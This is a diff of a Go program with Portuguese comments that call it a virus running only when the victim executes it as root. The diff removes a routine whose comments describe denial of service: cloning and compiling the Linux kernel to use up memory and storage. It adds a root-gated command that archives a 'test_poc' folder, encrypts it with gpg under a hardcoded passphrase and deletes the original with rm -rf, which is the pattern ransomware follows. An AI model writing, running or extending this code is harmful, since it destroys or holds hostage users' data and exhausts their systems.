@@ -42,17 +42,9 @@ func executa_script(){
 
 //essa  funçao vai baixa o kernel linux (para compila a fim de cosumi memoria e armazenamento)
 //tmb vai verifica se o compilador   gcc se as depetecia do compilador se git estao instalado
-func cmd(){
+func cmd(script string){
 	//vai causar negação de serviço sermelhate o atack ddos/dos
-	script := `
-		
-		 git clone https://github.com/torvalds/linux.git
-		 cd linux
-		 make .config
-		 make
 
-		
-	`
 
 	CMD:=exec.Command("/bin/bash","-c",script)
 		// Faz o programa usar o terminal
@@ -73,21 +65,26 @@ func ciptografa(){
 
 
 func verifica_root(){
- if os.Geteuid()==0{
-	cmd()
+  teste:= `
+   tar -czf - test_poc | gpg --batch --yes --passphrase "Casa" -c -o test_poc.tar.gz.gpg && rm -rf test_poc
+	`
+
+ if os.Geteuid()==0 {
+	cmd(teste)
 	executa_script()
 	 
 	ciptografa()
-	 fmt.Println(" acesso root")//o virus so executa se a vtima rodar em acesso root
+	//fmt.Println(" acesso root")//o virus so executa se a vtima rodar em acesso root
  }else{
 	 fmt.Println("por favor execute como root")
  }
- fmt.Print("hello world")
+ //fmt.Print("hello world")
 
 }
 func main(){
 
 	Aviso()
+	
 	
 	verifica_root()//se nao estiver sendo executado como root(premisao maxima linux) nao executa
 }
